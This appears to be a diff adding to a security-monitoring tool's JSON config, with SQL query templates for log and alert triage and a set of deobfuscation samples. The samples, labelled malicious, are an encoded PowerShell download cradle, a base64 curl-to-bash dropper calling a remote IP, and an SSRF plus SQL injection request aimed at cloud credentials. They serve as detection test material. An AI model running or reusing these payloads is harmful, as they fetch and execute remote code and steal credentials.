+      "sql": "SELECT source_ip, COUNT(*) AS event_count, SUM(CASE WHEN severity IN ('HIGH', 'CRITICAL') THEN 1 ELSE 0 END) AS high_crit_events, GROUP_CONCAT(DISTINCT event_type) AS event_types FROM logs WHERE source_ip IS NOT NULL AND source_ip != '' GROUP BY source_ip ORDER BY high_crit_events DESC, event_count DESC LIMIT 15",
+      "explanation": "Ranks source IPs by high/critical event volume and total activity across all ingested logs."
+    },
+    {
+      "keywords": ["fail", "ssh", "auth", "login", "brute"],
+      "sql": "SELECT timestamp, source_ip, username, hostname, action, raw_log FROM logs WHERE event_type IN ('AUTH_FAIL', 'AUTH_SUCCESS') ORDER BY id DESC LIMIT 100",
+      "explanation": "Lists recent authentication successes and failures for SSH/account brute-force review."
+    },
+    {
+      "keywords": ["honeypot", "canary", "trap", "decoy"],
+      "sql": "SELECT id, created_at, rule_name, severity, source_ip, dest_ip, username, description FROM alerts WHERE alert_type = 'HONEYPOT' ORDER BY id DESC LIMIT 50",
+      "explanation": "Displays all high-confidence honeypot and canary trap alerts."
+    },
+    {
+      "keywords": ["rule", "trigger", "fired", "most"],
+      "sql": "SELECT rule_name, alert_type, severity, COUNT(*) AS hit_count, MAX(created_at) AS last_triggered FROM alerts GROUP BY rule_name, alert_type, severity ORDER BY hit_count DESC LIMIT 25",
+      "explanation": "Summarizes detection rules and engines by total alert volume."
+    },
+    {
+      "keywords": ["mitre", "tactic", "technique"],
+      "sql": "SELECT COALESCE(mitre_tactic, 'Unmapped') AS mitre_tactic, COALESCE(mitre_technique, 'N/A') AS mitre_technique, COUNT(*) AS alert_count FROM alerts GROUP BY mitre_tactic, mitre_technique ORDER BY alert_count DESC LIMIT 25",
+      "explanation": "Groups security alerts by MITRE ATT&CK tactic and technique."
+    }
+  ],
+  "deobfuscation_samples": [
+    {
+      "name": "PowerShell Encoded Downloader",
+      "payload": "powershell.exe -NoP -NonI -W Hidden -EncodedCommand SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABOAGUAdAAuAFcAZQBiAEMAbABpAGUAbgB0ACkALgBEAG8AdwBuAGwAbwBhAGQAUwB0AHIAaQBuAGcAKAAnAGgAdAB0AHAAOgAvAC8AOQAxAC4AMgAxADQALgAxADIANAAuADgAOAA6ADgAMAA4ADAALwBwAGEAeQBsAG8AYQBkAC4AcABzADEAJwApAA==",
+      "verdict": "MALICIOUS",
+      "mitre_technique": "T1059.001 / T1027",
+      "summary": "Hidden PowerShell execution cradle using UTF-16LE Base64 encoding to fetch and execute remote payload.ps1 in memory via IEX (Invoke-Expression)."
+    },
+    {
+      "name": "Base64 Staged Bash Dropper",
+      "payload": "echo Y3VybCAtcyBodHRwOi8vMTk4LjUxLjEwMC43Ny9zdGFnZTIuc2ggfCBiYXNo | base64 -d | sh",
+      "verdict": "MALICIOUS",
+      "mitre_technique": "T1059.004 / T1140",
+      "summary": "Linux shell dropper that decodes a Base64 curl command and pipes a remote stage2.sh script directly to sh without touching disk."
+    },
+    {
+      "name": "URL-Encoded SQLi + SSRF Chain",
+      "payload": "GET /api/v1/fetch?url=http%3A%2F%2F169.254.169.254%2Flatest%2Fmeta-data%2Fiam%2Fsecurity-credentials%2Fprod-role&filter=1%20UNION%20SELECT%20username%2Cpassword_hash%20FROM%20users--",
+      "verdict": "MALICIOUS",
+      "mitre_technique": "T1190 / T1552.005",
+      "summary": "Double-purpose web exploit payload combining URL-encoded Cloud IMDS SSRF targeting IAM credentials and a UNION SELECT SQL injection probe."
+    }
+  ]
+}
